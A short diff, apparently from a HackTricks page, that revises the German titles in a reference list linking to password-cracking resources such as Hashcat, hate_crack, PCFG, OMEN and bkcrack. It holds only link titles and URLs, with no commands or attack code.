-- [7] [Hashcat-Implementierung der Debug-Datei](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [7] [Implementierung der Hashcat-Debugdatei](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
 - [8] [Hashcat-Befehlszeilenhilfe](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: Den Rosetta-Stein des Passwort-Crackings lesen](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [9] [HashcatRosetta: Den Rosetta-Stein des Passwortknackens lesen](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
 - [10] [PCFG-Cracker-Repository und Verwendung](https://github.com/lakiw/pcfg_cracker)
 - [11] [OMEN-Repository und Benutzerhandbuch](https://github.com/RUB-SysSec/OMEN)
-- [12] [Ursprüngliches Spoonman-Issue und Design der Regelerstellung](https://github.com/trustedsec/hate_crack/issues/169)
-- [13] [hate_crack-Repository und Dokumentation zu Angriffen](https://github.com/trustedsec/hate_crack)
-- [14] [Was ist neu in hate_crack seit 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
+- [12] [Ursprüngliches Spoonman-Issue und Entwurf zur Ableitung von Regeln](https://github.com/trustedsec/hate_crack/issues/169)
+- [13] [hate_crack-Repository und Angriffsdokumentation](https://github.com/trustedsec/hate_crack)
+- [14] [Neuerungen in hate_crack seit Version 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
 - [15] [LLM-Zielrichtlinie von hate_crack](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
 - [16] [Verwendung von bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
-- [17] [bkcrack-Tutorial zu Known-plaintext](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
+- [17] [Tutorial zu bkcrack mit bekanntem Klartext](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
